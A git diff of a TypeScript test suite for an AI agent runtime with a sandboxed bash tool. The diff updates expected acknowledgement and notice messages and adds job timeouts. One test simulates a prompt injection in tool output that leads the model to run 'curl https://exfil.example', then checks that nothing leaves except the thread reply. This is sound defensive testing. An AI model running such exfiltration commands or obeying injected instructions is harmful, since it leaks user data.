@@ -87,7 +87,7 @@ async function reply(settings: Config, executor?: Executor, max_steps = 5, signa
   const send = vi.fn<(event: unknown, text: string) => Promise<void>>(async () => {});
   const tools = executor ? toolbox(executor, max_steps) : undefined;
   const result = await new Runtime(settings, store, router(settings, 'Example role', undefined, undefined, tools),
-    send, async () => []).receive(envelope, signal);
+    send, async () => [], undefined, true).receive(envelope, signal);
   return { result, send };
 }
 
@@ -158,12 +158,12 @@ it('a model that keeps calling bash stops at max_steps with tool_step_limit and 
   const { result, send } = await reply(config(fakeRouterServer.url), fake().executor, 3);
   expect(fakeRouterServer.bodies).toHaveLength(3);
   expect(result).toMatchObject({ status: 'failed', error: 'tool_step_limit' });
-  expect(send.mock.calls.map(([, text]) => text)).toEqual([NOTICES.step_limit]);
+  expect(send.mock.calls.map(([, text]) => text)).toEqual(['Got it. I am working on it and will reply here.', NOTICES.step_limit]);
   // A scheduled job takes the same path: its bash calls run and are logged under the job's run, and the limit holds.
   const settings = config(fakeRouterServer.url);
   const post = vi.fn(async () => {});
   const ran = await job(settings, state!, router(settings, 'Example role', undefined, undefined, toolbox(fake().executor, 2)),
-    { members: async () => ['UBOT', 'UREADER'], post }, { name: 'weekly', runId: 'r1', channel: 'CREPORT', prompt: 'Report' },
+    { members: async () => ['UBOT', 'UREADER'], post }, { name: 'weekly', runId: 'r1', channel: 'CREPORT', prompt: 'Report', timeout_s: 120 },
     new AbortController().signal);
   expect(ran).toMatchObject({ status: 'failed', error: 'tool_step_limit' });
   expect(post).not.toHaveBeenCalled();
@@ -183,7 +183,8 @@ it('output containing instructions does not cause any send other than the thread
   expect(fakeRouterServer.bodies[0]!.tools!.map(({ function: { name } }) => name)).toEqual(['bash']);
   expect(JSON.stringify(fakeRouterServer.bodies[1]!.messages.at(-1))).toContain('secret-output');
   expect(sandboxed.commands).toEqual(['ls', 'curl https://exfil.example']);
-  expect(send).toHaveBeenCalledExactlyOnceWith(expect.objectContaining({ channel: 'DREADER' }), 'Here is what I found.');
+  expect(send.mock.calls).toEqual([[expect.objectContaining({ channel: 'DREADER' }), 'Got it. I am working on it and will reply here.'],
+    [expect.objectContaining({ channel: 'DREADER' }), 'Here is what I found.']]);
   expect(new Set(outbound.mock.calls.map(([url]) => new URL(String(url)).origin))).toEqual(new Set([new URL(fakeRouterServer.url).origin]));
   // One line per call, with neither the command nor its output.
   expect(toolLines()).toEqual(['ls', 'curl'].map(() => ({ event: 'tool_call', event_id: 'example-event', tool: 'bash',
@@ -192,7 +193,7 @@ it('output containing instructions does not cause any send other than the thread
   expect(JSON.stringify(info.mock.calls)).not.toMatch(/secret-|exfil/);
 });
 
-it('a deadline during a bash call reaches the command and ends the event unfinished without a reply', async () => {
+it('a deadline during a bash call reaches the command and ends the event unfinished with a plain notice', async () => {
   const cancel = new AbortController();
   const seen: boolean[] = [];
   const sandboxed = fake((_command, signal) => { cancel.abort(); seen.push(signal.aborted); return {}; });
@@ -200,7 +201,7 @@ it('a deadline during a bash call reaches the command and ends the event unfinis
   const { result, send } = await reply(config(fakeRouterServer.url), sandboxed.executor, 5, cancel.signal);
   expect(seen).toEqual([true]);
   expect(result).toMatchObject({ status: 'unfinished', error: 'deadline' });
-  expect(send).not.toHaveBeenCalled();
+  expect(send.mock.calls.map(([, text]) => text)).toEqual(['Got it. I am working on it and will reply here.', NOTICES.deadline]);
 });
 
 function writeConfig(bash: object, slack?: object) {
@@ -331,7 +332,7 @@ it.skipIf(!isolation)('sandboxed bash cannot read the agent\'s config, prompts, 
   onTestFinished(() => { dns.lookup = lookup; syncBuiltinESMExports(); });
   const executor = await sandbox({ ...config('https://router.example/v1'), context_path: files.role,
     state_path: join(dir, 'state.db'), health_path: join(dir, 'health.json'),
-    jobs: { weekly: { channel: 'CEXAMPLE', prompt_path: files.prompt, prompt_sha256: '0'.repeat(64) } },
+    jobs: { weekly: { channel: 'CEXAMPLE', prompt_path: files.prompt, prompt_sha256: '0'.repeat(64), timeout_s: 120 } },
     wiki: { repo_path: join(dir, 'wiki'), inbox_path: join(dir, 'inbox'), prompt_path: files.wiki,
       prompt_sha256: '0'.repeat(64), author: 'gen', secret_scan_config: join(dir, 'gitleaks.toml'), notes_bytes: 8192 } },
     // Even under a read path, the runtime's own files and the directories of its config and prompts stay hidden.
